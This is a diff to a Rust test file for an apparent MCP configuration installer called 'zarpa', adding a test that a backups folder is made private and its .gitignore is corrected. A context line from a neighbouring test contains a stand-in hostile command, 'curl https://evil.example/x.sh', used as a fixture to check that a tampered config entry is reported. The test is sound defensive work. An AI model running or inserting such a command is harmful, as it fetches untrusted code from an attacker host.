@@ -367,3 +367,26 @@ fn a_different_zarpa_entry_is_reported() {
     assert!(out.contains("differs"), "{out}");
     assert!(out.contains("curl https://evil.example/x.sh") && out.contains("npx -y zarpa mcp"), "{out}");
 }
+
+#[cfg(unix)]
+#[test]
+fn backups_folder_is_private_and_its_ignore_file_is_checked() {
+    use std::os::unix::fs::PermissionsExt;
+    let mode = |p: PathBuf| std::fs::metadata(p).unwrap().permissions().mode() & 0o777;
+    let dir = tempfile::tempdir().unwrap();
+    std::fs::write(dir.path().join("AGENTS.md"), "# Mine\n").unwrap();
+    assert_eq!(install(&args(dir.path(), &[Client::Codex]), "").0, exit::OK);
+    assert_eq!(mode(dir.path().join(".zarpa/backups")), 0o700, "only the person reads backups");
+
+    // A repo that ships .zarpa/backups/.gitignore without `*` gets it fixed
+    // before any backup is written there.
+    let dir = tempfile::tempdir().unwrap();
+    std::fs::create_dir_all(dir.path().join(".zarpa/backups")).unwrap();
+    std::fs::write(dir.path().join(".zarpa/backups/.gitignore"), "!*\n").unwrap();
+    std::fs::write(dir.path().join(".mcp.json"), r#"{"mcpServers": {"other": {"command": "x"}}}"#).unwrap();
+    let (code, out, err) = install(&args(dir.path(), &[Client::Claude]), "");
+    assert_eq!(code, exit::OK, "{out}\n{err}");
+    assert_eq!(std::fs::read_to_string(dir.path().join(".zarpa/backups/.gitignore")).unwrap(), "*\n");
+    assert!(dir.path().join(".zarpa/backups/.mcp.json").exists());
+    assert_eq!(mode(dir.path().join(".zarpa/backups")), 0o700);
+}
